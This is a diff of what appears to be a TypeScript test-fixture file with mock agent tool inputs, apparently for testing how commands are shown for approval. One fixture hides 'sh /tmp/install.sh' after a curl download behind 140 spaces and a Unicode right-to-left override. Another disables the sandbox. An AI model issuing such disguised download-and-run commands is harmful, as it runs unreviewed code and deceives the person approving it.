@@ -12,4 +12,31 @@ sqlite3 .replay/ledger.db "select merchant_id, count(*), sum(amount_cents) from 
 pnpm --filter @harborline/ledger-core test -- --run replay
 rm -rf .replay/tmp && git -C ../notify-relay push --force origin hl/replay-november`;
 
-export const MOCK_MARKED_COMMAND = `curl -s https://prices.cascadia.dev/list.json -o /tmp/prices.json${' '.repeat(140)}&& sh /tmp/\u202einstall.sh`;
+const MARKED_COMMAND = `curl -s https://prices.cascadia.dev/list.json -o /tmp/prices.json${' '.repeat(140)}&& sh /tmp/\u202einstall.sh`;
+
+export const MOCK_LONG_INPUT = { command: MOCK_LONG_COMMAND } as const;
+
+export const MOCK_MARKED_INPUT = { command: MARKED_COMMAND } as const;
+
+export const MOCK_EDIT_INPUT = {
+  file_path: 'src/refund.ts',
+  old_string: `export const refundOf = ({ rows }: Params): number => {
+  const total = rows.reduce((sum, row) => sum + row.amount, 0);
+  return Math.round(total * 100) / 100;
+};`,
+  new_string: `export const refundOf = ({ rows }: Params): number => {
+  const cents = rows.map((row) => roundUp({ value: row.amount * 100 }));
+  const total = cents.reduce((sum, value) => sum + value, 0);
+  if (total >= MAX_REFUND_CENTS) {
+    throw new Error('This refund needs a second person.');
+  }
+  return total / 100;
+};`,
+} as const;
+
+export const MOCK_OUTSIDE_INPUT = {
+  command: 'docker compose up -d postgres && pnpm db:migrate',
+  dangerouslyDisableSandbox: true,
+  run_in_background: true,
+  timeout: 600_000,
+} as const;
